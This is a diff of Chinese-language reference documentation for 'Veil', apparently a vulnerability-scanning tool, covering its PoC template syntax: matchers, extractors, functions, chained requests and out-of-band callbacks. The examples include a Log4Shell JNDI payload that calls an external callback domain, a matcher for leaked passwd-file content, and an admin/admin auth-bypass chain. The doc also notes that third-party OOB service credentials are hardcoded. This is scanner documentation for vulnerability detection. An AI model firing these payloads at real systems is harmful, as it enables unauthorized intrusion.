-> 当 LHS 为整数且 RHS 能被转换为整数时，使用整数比较；否则退化为字符串比较。
+| 运算符          | 匹配优先级 | 适用类型     | 区分大小写 | 说明                                               |
+|---------------|----------|------------|----------|----------------------------------------------------| 
+| `not_contains`| 1（最先） | 字符串       | ❌ 否    | 左值不包含右值子串                                  |
+| `starts_with` | 2        | 字符串       | ✅ 是    | 左值以右值开头                                      |
+| `ends_with`   | 3        | 字符串       | ✅ 是    | 左值以右值结尾                                      |
+| `contains`    | 4        | 字符串       | ❌ 否    | 左值包含右值子串                                    |
+| `matches`     | 5        | 字符串       | ❌ 否    | 左值匹配正则表达式                                  |
+| `==`          | 6        | 整数/字符串/布尔 | ✅ 是 | 完全相等                                           |
+| `!=`          | 7        | 整数/字符串/布尔 | ✅ 是 | 不等于                                             |
+| `<=`          | 8        | 整数         | —        | 小于等于                                           |
+| `>=`          | 9        | 整数         | —        | 大于等于                                           |
+| `<`           | 10       | 整数         | —        | 小于                                               |
+| `>`           | 11（最后）| 整数         | —        | 大于                                               |
 
----
+> **运算符匹配优先级说明：** 解析器从长到短尝试匹配运算符。`not_contains` 先于 `contains` 匹配，避免 `not_contains` 被误拆为 `not` + `contains`。`<=` 和 `>=` 先于 `<` 和 `>` 匹配，避免 `<=` 被误拆。
+>
+> **文字运算符**（`not_contains`、`starts_with`、`ends_with`、`contains`、`matches`）必须前后有空白字符。
+> **符号运算符**（`==`、`!=`、`<=`、`>=`、`<`、`>`）前后允许有空白也允许没有。
 
 ### 6.3 逻辑运算符与优先级
 
@@ -362,13 +819,11 @@ Host: {{Hostname}}
 | `\|\|`    | 低           | 或（OR），任意一边为 true 就为 true |
 
 **求值顺序：**
+
 1. 先分割 `||`（最低优先级）
 2. 再分割 `&&`
 3. 最后处理 `not`/`!` 前缀和括号
-
-> 括号、引号内的字符串以及正则 `/pattern/` 内的 `||` / `&&` 不会被当作逻辑运算符分割。
-
----
+4. 括号、引号内的字符串以及正则 `/pattern/` 内的 `||` / `&&` 不会被当作逻辑运算符分割
 
 ### 6.4 每个运算符详解
 
@@ -387,7 +842,7 @@ Host: {{Hostname}}
 
 #### `!=`（不等于）
 
-与 `==` 逻辑相反。
+与 `==` 逻辑相反，支持相同的数据类型。
 
 ```poc
 #@ matcher: status_code != 404
@@ -397,7 +852,7 @@ Host: {{Hostname}}
 
 #### `<`、`>`、`<=`、`>=`（数值比较）
 
-**仅用于整数类型**（`status_code` / `status`）。
+**仅用于整数类型**（`status_code` / `status`）。当 LHS 为整数类型且 RHS 能被 `strconv.Atoi` 转换为整数时，使用整数比较。
 
 ```poc
 #@ matcher: status_code >= 200
@@ -408,7 +863,7 @@ Host: {{Hostname}}
 #### `contains`（包含）
 
 - 检查左值字符串**是否包含**右值子串
-- **不区分大小写**（源码：`strings.Contains(strings.ToLower(lhs), strings.ToLower(rhs))`）
+- **不区分大小写**（内部实现：`strings.Contains(strings.ToLower(lhs), strings.ToLower(rhs))`）
 - 右值必须加引号（单引号或双引号均可）
 
 ```poc
@@ -434,8 +889,8 @@ Host: {{Hostname}}
 - 自动在模式前添加 `(?is)` 标志：
   - `i`：**忽略大小写**
   - `s`：**点号 `.` 匹配换行符**
-- 正则写法：`/pattern/`（两端加斜杠）或直接写无引号的 pattern
-- 两端斜杠仅作为定界符，不是正则的一部分
+- 正则写法：用 `/pattern/` 包裹（斜杠仅作为定界符，不是正则的一部分）
+- 也可以直接写未加斜杠的 pattern（但不推荐）
 
 ```poc
 #@ matcher: body matches /root:\w+:\d+:\d+/
@@ -467,18 +922,20 @@ Host: {{Hostname}}
 #@ matcher: url ends_with ".php"
 ```
 
-#### `not`（非，前缀写法）
+#### `not` / `!`（非，前缀写法）
 
 ```poc
 #@ matcher: not body contains "permission denied"
 #@ matcher: !body contains "login required"
+#@ matcher: not (status_code == 200 && body contains "ok")
 ```
 
 > `not ` 和 `!` 完全等效，后面可以跟任意复杂表达式（包括带括号的复合表达式）。
+> `!` 后面紧跟 `=` 时（即 `!=`）不会被当作 NOT 前缀。
 
 #### 字符串右值的转义序列
 
-当右值用引号包裹时，支持以下转义：
+当右值用引号包裹时，**仅**支持以下三种转义：
 
 | 写法   | 含义       |
 |------|----------|
@@ -486,11 +943,38 @@ Host: {{Hostname}}
 | `\t` | Tab 键    |
 | `\r` | 回车符     |
 
+> ⚠️ **重要限制：不支持 `\"` 转义！** 引号字符串内的 `\"` **不会**被反转义为双引号 `"`，而是会按字面值 `\"` 进行比较。这意味着如果需要匹配包含双引号 `"` 的内容，**不能**使用 `contains` + `\"` 的方式。
+
+**错误写法（无法匹配）：**
+
+```poc
+# ❌ 错误！ \"id 不会被解析为 "id，实际比较的是字面字符串 \"id（含反斜杠）
+#@ matcher: body contains "[{\"id"
+```
+
+**正确的替代方案：**
+
+1. **使用 `matches` + 正则表达式**（推荐）：正则中 `"` 不需要转义，直接写即可
+```poc
+# ✅ 正确！正则中 " 无需转义
+#@ matcher: body matches /\[\{"id.*"name":/
+```
+
+2. **使用单引号包裹**：单引号内可以自由使用双引号字符
+```poc
+# ✅ 正确！单引号内双引号不需要转义
+#@ matcher: body contains '{"id'
+```
+
+3. **拆分为不含引号的子串匹配**：避开引号字符
+```poc
+# ✅ 正确！拆成两部分，避免引号
+#@ matcher: body contains "[{" && body contains "name"
+```
+
 ```poc
 #@ matcher: body contains "line1\nline2"
 ```
-
----
 
 ### 6.5 多条 Matcher 与 condition
 
@@ -514,36 +998,34 @@ Host: {{Hostname}}
 #@ matcher: body contains "mysql_fetch"
 ```
 
-> **注意：** 单条 matcher 内部也可以用 `&&` / `||` 组合复杂逻辑。  
-> `#@ condition:` 控制的是**多条 matcher 行之间**的关系。
+> **重要区分：**
+> - `#@ condition:` 控制的是**多条 matcher 行之间**的关系
+> - 单条 matcher 内部也可以用 `&&` / `||` 组合复杂逻辑
 
 ---
 
 ## 7. 提取器（Extractor）完整参考
 
-提取器格式：`#> extract: key=value, key=value, ...`
+格式：`#> extract: key=value, key=value, ...`
 
 提取器从 HTTP 响应中抓取一个值，存入指定变量名，供**后续请求块**通过 `{{变量名}}` 引用。
 
----
-
 ### 7.1 提取来源（from）完整列表
 
-| `from` 值                   | 说明                                                 |
-|---------------------------|------------------------------------------------------|
-| `body`（默认，空时也是 body）| 完整响应体文本                                        |
-| `url`                     | 最终响应的 URL                                        |
-| `status_code`             | HTTP 状态码（以**字符串**形式返回，如 `"200"`）        |
-| `status`                  | 同 `status_code`，完全等效                            |
-| `header` / `headers`      | 所有响应头拼接成的字符串，格式为 `key: value\n` 逐行  |
-| `header["Header-Name"]`   | 指定响应头的值，Header 名不区分大小写                 |
-| `header['Header-Name']`   | 同上，支持单引号                                      |
-| `headers["Header-Name"]`  | 同上，`header` 和 `headers` 等效                     |
-| `headers.header-name`     | 点号语法，Header 名转为小写后查找                     |
+| `from` 值                    | 说明                                                 |
+|----------------------------|------------------------------------------------------|
+| `body`（默认，空时也是 body） | 完整响应体文本                                        |
+| `url`                      | 最终响应的 URL（跟随重定向后的实际地址）                |
+| `status_code`              | HTTP 状态码（以**字符串**形式返回，如 `"200"`）        |
+| `status`                   | 同 `status_code`，完全等效                            |
+| `header` / `headers`       | 所有响应头拼接成的字符串，格式为 `key: value\n` 逐行  |
+| `header["Header-Name"]`    | 指定响应头的值，Header 名不区分大小写                 |
+| `header['Header-Name']`    | 同上，支持单引号                                      |
+| `headers["Header-Name"]`   | 同上，`header` 和 `headers` 等效                     |
+| `headers.header-name`      | 点号语法，Header 名转为小写后查找                     |
+| `header.header-name`       | 同上                                                  |
 
 > 如果 `from` 指定的值无法识别，默认退回到 `body`。
-
----
 
 ### 7.2 提取方法完整列表
 
@@ -554,11 +1036,7 @@ Host: {{Hostname}}
 | `kval`    | `kval=key`     | Key=Value 格式提取                |
 | `xpath`   | `xpath=//path` | XPath 提取（当前为**空实现**，始终返回空字符串）|
 
-> **方法选择优先级（从源码 switch-case 顺序）：**  
-> `regex` > `json` > `xpath` > `kval`  
-> 若同时写了多个方法，只有第一个匹配的会生效。
-
----
+**方法选择优先级（从 parser.go 的 switch-case 顺序）：** `regex` > `json` > `xpath` > `kval`。若同时写了多个方法关键字，只有按此优先级排在最前的会生效。
 
 ### 7.3 提取器参数完整列表
 
@@ -566,14 +1044,23 @@ Host: {{Hostname}}
 |------------|--------|---------|--------------------------------------------------|
 | `name`     | ✅ 必填  | —       | 变量名，用于后续 `{{变量名}}` 引用；必须是合法标识符 |
 | `from`     | 否      | `body`  | 提取来源（见 7.1）                                |
-| `regex`    | 见说明  | —       | 正则表达式（三种方法之一）                         |
-| `json`     | 见说明  | —       | JSON 路径（三种方法之一）                          |
+| `regex`    | 见说明  | —       | 正则表达式（四种方法之一）                         |
+| `json`     | 见说明  | —       | JSON 路径（四种方法之一）                          |
 | `xpath`    | 见说明  | —       | XPath 表达式（空实现）                            |
-| `kval`     | 见说明  | —       | Key 名称（三种方法之一）                          |
-| `group`    | 否      | `1`     | 正则捕获组编号，`0`=整个匹配，`1`=第一捕获组，以此类推 |
-| `internal` | 否      | `false` | 设为 `true` 或 `1` 时，该变量不输出到报告，仅用于链式传递 |
+| `kval`     | 见说明  | —       | Key 名称（四种方法之一）                          |
+| `group`    | 否      | `1`     | 正则捕获组编号，`0`=整个匹配，`1`=第一捕获组       |
+| `internal` | 否      | `false` | 设为 `true` 或 `1` 时，该变量不输出到报告          |
 
----
+**KV 解析器（parseKV）的值格式支持：**
+
+| 值格式               | 示例                            | 说明                        |
+|---------------------|--------------------------------|----------------------------|
+| `/pattern/`         | `regex=/root:(\w+)/`           | 正则模式（斜杠定界）         |
+| `"quoted"`          | `name="csrf_token"`            | 双引号包裹                   |
+| `'quoted'`          | `name='csrf_token'`            | 单引号包裹                   |
+| `plain`             | `name=token`                   | 无引号（读到逗号为止）       |
+
+> 正则和引号内的反斜杠 `\` 会被作为转义字符处理（`\\` → 字面 `\`）。
 
 ### 7.4 各方法详解
 
@@ -588,78 +1075,57 @@ Host: {{Hostname}}
 - 若 group 超出实际捕获组数量，返回整个匹配（`m[0]`）
 
 ```poc
-# 提取 CSRF token（第一捕获组）
 #> extract: name=csrf, from=body, regex=/name="csrf_token" value="([^"]+)"/, group=1
-
-# 提取整个匹配（group=0）
 #> extract: name=version_line, from=body, regex=/Apache\/[\d.]+/, group=0
-
-# 提取第二捕获组
 #> extract: name=user_id, from=body, regex=/("id"\s*:\s*(\d+))/, group=2
-
-# 从响应头中提取
 #> extract: name=redirect_url, from=header["location"], regex=/(.+)/, group=1
 ```
 
 #### `json`（JSON 路径提取）
 
-- 路径格式：`$.field.subfield` 或 `.field.subfield` 或 `field.subfield`（前缀 `$` 和 `.` 会被自动去掉）
+- 路径格式：`$.field.subfield` 或 `.field.subfield` 或 `field.subfield`
+- 前缀 `$` 和开头的 `.` 会被自动去掉
+- 路径按 `.` 分割为段（segment），逐级深入 JSON 结构
 - 支持数组下标：用数字作为路径段，如 `$.users.0.name` 表示 `users[0].name`
-- 路径不区分大小写（直接使用 JSON key 的原始大小写）
-- 若路径不存在，返回空字符串
+- JSON key 匹配是**区分大小写**的（直接使用原始 key）
+- 若路径不存在或类型不匹配，返回空字符串
 - 返回值通过 `fmt.Sprintf("%v", value)` 转为字符串
+- `nil` 值返回空字符串
 
 ```poc
-# 提取嵌套字段
 #> extract: name=token, from=body, json=$.data.access_token
-
-# 提取数组第一个元素的字段
 #> extract: name=first_user, from=body, json=$.users.0.email
-
-# 省略 $. 前缀
 #> extract: name=status, from=body, json=code
-
-# 提取数字
 #> extract: name=total, from=body, json=$.pagination.total
 ```
 
 #### `kval`（Key=Value 提取）
 
 - 提取文本中 `key=value` 或 `key: value` 格式的值
-- 使用的正则模式：`` `(?i)KEY\s*[=:]\s*([^\s,;&'"<>]+)` ``
+- 使用的正则模式：`(?i)KEY\s*[=:]\s*([^\s,;&'"<>]+)`
 - Key 匹配**不区分大小写**
 - 提取内容到第一个空白字符、`,`、`;`、`&`、`'`、`"`、`<`、`>` 为止
 
 ```poc
-# 从 body 中提取 token=xxx
 #> extract: name=session, from=body, kval=PHPSESSID
-
-# 从响应头中提取 server 值
 #> extract: name=server_info, from=headers, kval=Server
-
-# 从 body 中提取配置键值
 #> extract: name=db_host, from=body, kval=database_host
 ```
 
 #### `xpath`（XPath 提取，空实现）
 
-> ⚠️ **当前版本 XPath 提取器是空实现，永远返回空字符串。**  
-> 若需要使用 XPath，需要在 `extractor.go` 中集成 `antchfx/xpath` 或 `golang.org/x/net/html` 库。
+> ⚠️ **当前版本 XPath 提取器是空实现，永远返回空字符串。** 语法可以通过验证，但运行时不会提取到任何值。需集成 `antchfx/xpath` 或 `golang.org/x/net/html` 库才能生效。
 
 ```poc
-# 语法合法，但当前版本不会返回任何值
 #> extract: name=title, from=body, xpath=//title/text()
 ```
 
 #### `internal`（内部变量）
 
-将 `internal=true` 或 `internal=1` 标记的变量**不会出现在扫描报告和终端输出中**，但仍然可以在后续请求中引用。适合用于中间步骤（如认证 Token）。
+将 `internal=true` 或 `internal=1` 标记的变量**不会出现在扫描报告和终端输出中**，但仍然可以在后续请求中通过 `{{变量名}}` 引用。适合用于中间步骤（如认证 Token）。
 
 ```poc
-# 提取 token，标记为内部，不输出到报告
 #> extract: name=auth_token, from=body, json=$.token, internal=true
-
-# 提取到的 auth_token 仍然可以在下一个请求中使用
 ```
 
 ---
@@ -668,18 +1134,21 @@ Host: {{Hostname}}
 
 格式：`{{表达式}}`
 
-占位符可以出现在：请求路径、请求头（键名和值）、请求体。  
+占位符可以出现在：请求路径、请求头（键名和值）、请求体。
 **不能**出现在匹配器表达式内部（匹配器对纯文本操作，占位符不做二次解析）。
 
-解析引擎先查函数，再查动态内置变量，再查存储变量（先区分大小写，再不区分大小写），最后保持原样 `{{表达式}}`。
+**解析引擎求值顺序：**
 
----
+1. 判断是否是函数调用（`name(args)` 格式）→ 调用对应函数
+2. 查动态内置变量（`random_ua`、`timestamp`）
+3. 查存储变量（先区分大小写精确匹配，再不区分大小写回退匹配）
+4. 以上都不匹配 → 保持原样 `{{表达式}}`（不替换）
 
 ### 8.1 内置变量完整列表
 
 以下变量由 Veil 在扫描时根据**目标 URL** 自动生成，无需 `#$` 定义。
 
-| 变量名           | 说明                                                | 举例（目标：`https://example.com:8080/app`）|
+| 变量名           | 说明                                                | 示例（目标：`https://example.com:8080/app`）|
 |----------------|---------------------------------------------------|------------------------------------------|
 | `{{Hostname}}`  | 仅主机名，不含端口                                  | `example.com`                            |
 | `{{Host}}`      | 主机名:端口                                         | `example.com:8080`                       |
@@ -688,48 +1157,42 @@ Host: {{Hostname}}
 | `{{Scheme}}`    | 协议部分                                           | `https`                                  |
 | `{{Port}}`      | 端口号字符串（若 URL 未写端口，https 默认 443，http 默认 80）| `8080`                          |
 | `{{Path}}`      | URL 路径部分（若无路径，值为 `/`）                  | `/app`                                   |
-| `{{random_ua}}` | 每次调用随机返回以下 5 个 UA 字符串中的一个：Chrome Win/Mac/Linux、Firefox Win/Mac | 见下方 |
+| `{{random_ua}}` | 每次调用随机返回 5 个 UA 字符串中的一个              | 见下方                                    |
 | `{{timestamp}}` | 当前 Unix 时间戳（十进制整数字符串）                | `1711900000`                             |
-| `{{oob_domain}}`| OOB 回调域名，需通过命令行 `-oob-domain xxx` 指定   | `abc.oast.fun`                           |
-| `{{oob_host}}`  | 同 `oob_domain`，完全等效                          | `abc.oast.fun`                           |
-| `{{oob_url}}`   | `http://oob_domain`                               | `http://abc.oast.fun`                    |
+| `{{oob_domain}}`| OOB 回调域名，由 OOB 管理器自动生成（无需任何参数）  | `abc123.kvdu84.ceye.io`                  |
+| `{{oob_host}}`  | 同 `oob_domain`，完全等效                          | `abc123.kvdu84.ceye.io`                  |
+| `{{oob_url}}`   | `http://{{oob_domain}}`                           | `http://abc123.kvdu84.ceye.io`           |
 
 **`{{random_ua}}` 包含的 UA 字符串（5 个）：**
 
-```
-Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 ... Chrome/122.0.0.0 Safari/537.36
-Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 ... Chrome/122.0.0.0 Safari/537.36
-Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 ... Chrome/122.0.0.0 Safari/537.36
-Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
-Mozilla/5.0 (Macintosh; Intel Mac OS X 14.3; rv:123.0) Gecko/20100101 Firefox/123.0
-```
-
----
+- Chrome on Windows 10 (122.0)
+- Chrome on macOS 10.15.7 (122.0)
+- Chrome on Linux x86_64 (122.0)
+- Firefox on Windows 10 (123.0)
+- Firefox on macOS 14.3 (123.0)
 
 ### 8.2 内置函数完整列表
 
-| 函数名             | 参数数量    | 说明                                   |
-|------------------|-----------|--------------------------------------|
-| `base64`         | 1         | Base64 标准编码（Standard Encoding，含 `=` 填充） |
-| `base64_decode`  | 1         | Base64 解码（自动尝试有无 `=` 填充两种格式） |
-| `url_encode`     | 1         | URL 编码（`net/url.QueryEscape`，空格变 `+`） |
-| `url_decode`     | 1         | URL 解码（`net/url.QueryUnescape`）    |
-| `md5`            | 1         | MD5 哈希，返回 32 位小写十六进制字符串  |
-| `sha1`           | 1         | SHA-1 哈希，返回 40 位小写十六进制字符串 |
-| `sha256`         | 1         | SHA-256 哈希，返回 64 位小写十六进制字符串 |
-| `hex_encode`     | 1         | 十六进制编码（每字节变两个十六进制字符） |
-| `hex_decode`     | 1         | 十六进制解码（十六进制字符串 → UTF-8）  |
-| `to_lower`       | 1         | 字符串转小写                           |
-| `to_upper`       | 1         | 字符串转大写                           |
-| `trim`           | 1         | 去除字符串首尾的空白字符               |
-| `len`            | 1         | 返回字符串**字节长度**（非 Unicode 字符数） |
-| `reverse`        | 1         | 按 Unicode 字符（rune）反转字符串      |
-| `replace`        | 3         | 将字符串中**所有**出现的 old 替换为 new |
-| `concat`         | 1 或更多  | 将所有参数拼接为一个字符串（可变参数）  |
-| `random_str`     | 0 或 1    | 随机小写字母字符串；参数为长度（默认 8） |
-| `random_int`     | 0 或 2    | 随机整数；参数为 `min, max`（默认 0, 65535），范围 `[min, max)`  |
-
----
+| 函数名             | 最少参数 | 最多参数 | 说明                                   |
+|------------------|---------|---------|--------------------------------------|
+| `base64`         | 1       | 1       | Base64 标准编码（含 `=` 填充）         |
+| `base64_decode`  | 1       | 1       | Base64 解码（自动尝试有无填充）        |
+| `url_encode`     | 1       | 1       | URL 编码（空格变 `+`）                 |
+| `url_decode`     | 1       | 1       | URL 解码                              |
+| `md5`            | 1       | 1       | MD5 哈希，32 位小写十六进制            |
+| `sha1`           | 1       | 1       | SHA-1 哈希，40 位小写十六进制          |
+| `sha256`         | 1       | 1       | SHA-256 哈希，64 位小写十六进制        |
+| `hex_encode`     | 1       | 1       | 十六进制编码                          |
+| `hex_decode`     | 1       | 1       | 十六进制解码                          |
+| `to_lower`       | 1       | 1       | 字符串转小写                          |
+| `to_upper`       | 1       | 1       | 字符串转大写                          |
+| `trim`           | 1       | 1       | 去除首尾空白字符                      |
+| `len`            | 1       | 1       | 返回字符串**字节长度**                 |
+| `reverse`        | 1       | 1       | 按 Unicode rune 反转                  |
+| `replace`        | 3       | 3       | 替换所有出现的子串                    |
+| `concat`         | 1       | 不限    | 拼接所有参数                          |
+| `random_str`     | 0       | 1       | 随机小写字母字符串                    |
+| `random_int`     | 0       | 2       | 随机整数                              |
 
 ### 8.3 每个函数详解
 
@@ -745,18 +1208,14 @@ GET /protected HTTP/1.1
 Authorization: Basic {{base64({{user}}:{{pass}})}}
 ```
 
----
-
 #### `base64_decode(x)` — Base64 解码
 
-先尝试标准解码（含填充），失败则尝试 RawStdEncoding（无填充）。
+先尝试标准解码（自动补 `==` 填充），失败则尝试 RawStdEncoding（无填充）。两种都失败返回空字符串。
 
 ```poc
 #$ decoded = {{base64_decode(YWRtaW46cGFzc3dvcmQ=)}}
 # 结果：admin:password
 ```
-
----
 
 #### `url_encode(x)` — URL 编码
 
@@ -767,16 +1226,14 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 路径变为：/search?q=hello+world+%26+more
 ```
 
----
-
 #### `url_decode(x)` — URL 解码
+
+使用 `url.QueryUnescape`。解码失败时返回空字符串。
 
 ```poc
 #$ raw = {{url_decode(hello%20world%3D1)}}
 # 结果：hello world=1
 ```
-
----
 
 #### `md5(x)` — MD5 哈希
 
@@ -785,16 +1242,12 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：5f4dcc3b5aa765d61d8327deb882cf99
 ```
 
----
-
 #### `sha1(x)` — SHA-1 哈希
 
 ```poc
 #$ h = {{sha1(password)}}
 # 结果：5baa61e4c9b93f3f0682250b6cf8331b7ee68fd8
 ```
-
----
 
 #### `sha256(x)` — SHA-256 哈希
 
@@ -803,8 +1256,6 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：5e884898da28047151d0e56f8dc6292773603d0d6aabbdd62a11ef721d1542d8
 ```
 
----
-
 #### `hex_encode(x)` — 十六进制编码
 
 ```poc
@@ -812,16 +1263,14 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：414243
 ```
 
----
-
 #### `hex_decode(x)` — 十六进制解码
+
+十六进制字符串解码为 UTF-8。无效的十六进制输入返回空字符串。
 
 ```poc
 #$ str = {{hex_decode(48656c6c6f)}}
 # 结果：Hello
 ```
-
----
 
 #### `to_lower(x)` — 转小写
 
@@ -830,16 +1279,12 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：admin
 ```
 
----
-
 #### `to_upper(x)` — 转大写
 
 ```poc
 #$ up = {{to_upper(admin)}}
 # 结果：ADMIN
 ```
-
----
 
 #### `trim(x)` — 去除首尾空白
 
@@ -850,8 +1295,6 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：hello world
 ```
 
----
-
 #### `len(x)` — 字节长度
 
 返回字符串的**字节数**（不是 Unicode 字符数，中文等多字节字符每个字符计多个字节）。
@@ -860,8 +1303,6 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 #$ n = {{len(hello)}}
 # 结果：5
 ```
-
----
 
 #### `reverse(x)` — 反转字符串
 
@@ -872,23 +1313,14 @@ GET /search?q={{url_encode(hello world & more)}} HTTP/1.1
 # 结果：olleh
 ```
 
----
-
 #### `replace(x, old, new)` — 替换所有
 
-替换字符串 `x` 中**所有**出现的 `old` 为 `new`（使用 `strings.ReplaceAll`）。
+替换字符串 `x` 中**所有**出现的 `old` 为 `new`（使用 `strings.ReplaceAll`）。恰好需要 3 个参数。
 
 ```poc
 #$ result = {{replace(hello world world, world, veil)}}
 # 结果：hello veil veil
-
-POST /api HTTP/1.1
-Content-Type: application/json
-
-{"cmd":"{{replace({{payload}}, ', \')}}"}
 ```
-
----
 
 #### `concat(a, b, ...)` — 字符串拼接
 
@@ -897,73 +1329,74 @@ Content-Type: application/json
 ```poc
 #$ full_url = {{concat({{Scheme}}://, {{Hostname}}, /api/v1)}}
 # 结果：https://example.com/api/v1
-
-#$ header_val = {{concat(Bearer , {{token}})}}
 ```
-
----
 
 #### `random_str(n)` — 随机小写字母字符串
 
-- 参数 `n`：长度（整数），**可省略**，默认为 `8`
+- 参数 `n`：长度（整数），可省略，默认为 `8`
 - 字符集：`abcdefghijklmnopqrstuvwxyz`（26 个小写字母）
 - 每次调用结果不同
 
 ```poc
 #$ marker = {{random_str(16)}}
-# 示例结果：xkqtmzpwabcdefgh
-
 GET / HTTP/1.1
 X-Trace-Id: {{random_str()}}
 ```
 
----
-
 #### `random_int(min, max)` — 随机整数
 
-- 参数：`min, max`，两个整数，**可省略**，默认范围 `[0, 65535)`
+- 参数：`min, max`，两个整数，可省略，默认范围 `[0, 65535)`
 - 返回范围：`[min, max)`（包含 min，不包含 max）
 - 若 `max <= min`，直接返回 `min`
 
 ```poc
 #$ port = {{random_int(10000, 60000)}}
-# 示例结果：43210
-
 X-Random-Port: {{random_int(1024, 65535)}}
 ```
 
----
+**函数参数的解析规则：**
+
+- 参数用逗号 `,` 分隔
+- 参数可以用引号包裹（引号会被剥除）
+- 不加引号的参数如果是已定义的变量名，会自动解析为变量的值
+- 参数中可以包含 `{{...}}` 占位符（会被递归解析）
 
 ### 8.4 嵌套与迭代解析规则
 
 - 占位符支持**嵌套**：`{{base64({{payload}})}}`
 - 解析器对整个字符串最多执行 **8 轮**迭代替换，直到没有新的替换发生为止
 - 每轮只替换**最内层**（不含花括号嵌套）的 `{{...}}`，从内向外逐层展开
+- 正则匹配：`\{\{[^{}]+\}\}`（不匹配含有花括号的内容，因此外层等内层解析完后下一轮才能匹配）
 
 ```poc
 #$ payload = SELECT 1
 #$ encoded = {{base64({{url_encode({{payload}})}})}}
-# 第1轮：url_encode(SELECT 1) → SELECT+1
-# 第2轮：base64(SELECT+1) → U0VMRUNUKzE=
-# 最终：U0VMRUNUKzE=
+# 第1轮：{{payload}} → SELECT 1
+# 第2轮：{{url_encode(SELECT 1)}} → SELECT+1
+# 第3轮：{{base64(SELECT+1)}} → U0VMRUNUKzE=
 ```
 
 ---
 
-## 9. 多请求链式 POC（`---`）
+## 9. 多请求链式 PoC
 
 使用 `---`（独占一行，允许前后有空白字符）分隔多个请求块。
 
 **链式执行规则：**
 
-- 请求块按顺序执行
+- 请求块按顺序执行（按 `Index` 递增：0, 1, 2, ...）
 - 第 N 个请求块的**提取器**提取到的变量，从第 N+1 个请求块起可用
 - 每个请求块内的 matcher 都必须通过，才继续执行下一块
 - **任意一个**请求块的 matcher 不通过，立即终止，不报告漏洞
+- **任意一个**请求块发生网络错误（超时、连接失败等），立即终止
 - 所有请求块的 matcher 全部通过，才最终判定为漏洞存在
+- 最终结果的 `MatchedAt` 是最后一个请求的 `FinalURL`
+- **多值变量在链式请求中的行为**：每次迭代执行完整的请求链，而不是只重试单个请求
 
 ```poc
+## id: auth-bypass-001
 ## name: 两步认证绕过
+## author: hack007x
 ## severity: high
 
 # ── 请求 1：获取登录页面，提取 CSRF Token ──────────────
@@ -991,14 +1424,186 @@ _token={{csrf_token}}&username=admin&password=admin
 
 ---
 
-## 10. 注释规则
+## 10. OOB 带外回调系统
+
+OOB（Out-of-Band，带外）是通过第三方 DNS/HTTP 回调服务，验证目标是否真正触发了注入的技术手段（如 Log4Shell JNDI、SSRF、XXE 等）。
+
+### 10.1 工作原理
+
+```
+1. veil 启动时自动初始化 OOB 管理器（无需任何参数）
+2. 若模板需要 OOB，管理器为每次扫描生成唯一 token（12 位随机字母数字）
+3. 注入域名格式：<token>.<provider_base_domain>
+   e.g.  abc123xyz789.kvdu84.ceye.io
+4. 发送请求后等待 8 秒，再每 5 秒轮询一次，最多轮询 12 次（总等待约 68 秒）
+5. Provider API 返回命中记录 → oob_received = true
+6. 超时无回调 → oob_received = false
+```
+
+### 10.2 Provider 优先级与自动选择
+
+OOB 管理器按以下顺序尝试连接，使用第一个成功的 Provider：
+
+| 优先级 | Provider             | 类型           | 说明                                      |
+|-------|----------------------|----------------|------------------------------------------|
+| 1     | **ceye.io**          | DNS + HTTP     | 内置硬编码凭据，最稳定（需要网络可达 api.ceye.io） |
+| 2     | **interactsh**       | DNS + HTTP + SMTP | 公共实例 `oast.pro`，无需注册             |
+| 3     | **dnslog.cn**        | DNS            | 中国大陆备用，稳定性一般                   |
+| 4     | **dig.pm**           | DNS            | 最终备用                                  |
+
+> **ceye.io 凭据已内置**：domain `kvdu84.ceye.io`，token 硬编码在 `oob.go` 中。  
+> 如需更换凭据，修改 `oob.go` 顶部的 `ceyeDomain` 和 `ceyeToken` 常量后重新编译。  
+> 无需 `oob.yaml` 配置文件，启动时也不再读取该文件。
+
+### 10.3 OOB 自动检测逻辑
+
+Runner 会**自动检测**模板是否需要 OOB，无需手动设置任何标志。检测条件（满足任一即触发）：
+
+- 某个请求块设置了 `#@ oob: dns` 或 `#@ oob: http`
+- 某个请求块的 matcher 中含有 `oob_received`
+- 请求路径、Body、Header 值中含有 `{{oob_domain}}`、`{{oob_url}}` 或 `{{oob_host}}`
+- 任意 `#$` 变量的值中含有上述三个占位符
+
+### 10.4 在 PoC 中使用 OOB
+
+**基本步骤：**
+
+1. 在请求路径/头/体中注入 `{{oob_domain}}` 或 `{{oob_url}}`
+2. 添加 `#@ oob: dns`（或 `http`）声明期望的回调类型
+3. 添加 `#@ matcher: oob_received == true` 作为判定条件
+
+```poc
+GET / HTTP/1.1
+Host: {{Hostname}}
+User-Agent: ${jndi:ldap://{{oob_domain}}/test}
+
+#@ oob: dns
+#@ matcher: oob_received == true
+```
+
+**`#@ oob:` 的合法值：**
+
+| 值      | 触发场景                                    |
+|--------|---------------------------------------------|
+| `dns`  | 目标会发出 DNS 查询（Log4Shell、XXE 等）     |
+| `http` | 目标会发出 HTTP 请求（SSRF、curl 注入等）    |
+
+> **ceye.io 查询说明：** 管理器同时查询 ceye.io 的 `dns` 和 `http`（即 `request`）两种记录类型，  
+> 因此无论是 DNS 回调还是 HTTP 回调，`#@ oob: dns` 和 `#@ oob: http` 都能检测到。  
+> `oob` 指令主要用于文档说明和 validator 一致性检查，不影响实际轮询逻辑。
+
+### 10.5 OOB 占位符说明
+
+| 占位符            | 说明                                          | 示例值                           |
+|-----------------|----------------------------------------------|---------------------------------|
+| `{{oob_domain}}` | 完整的 OOB 回调域名（token + base domain）     | `abc123xyz789.kvdu84.ceye.io`  |
+| `{{oob_host}}`   | 同 `{{oob_domain}}`，完全等效                 | `abc123xyz789.kvdu84.ceye.io`  |
+| `{{oob_url}}`    | `http://{{oob_domain}}`（HTTP SSRF 场景用）   | `http://abc123xyz789.kvdu84.ceye.io` |
+
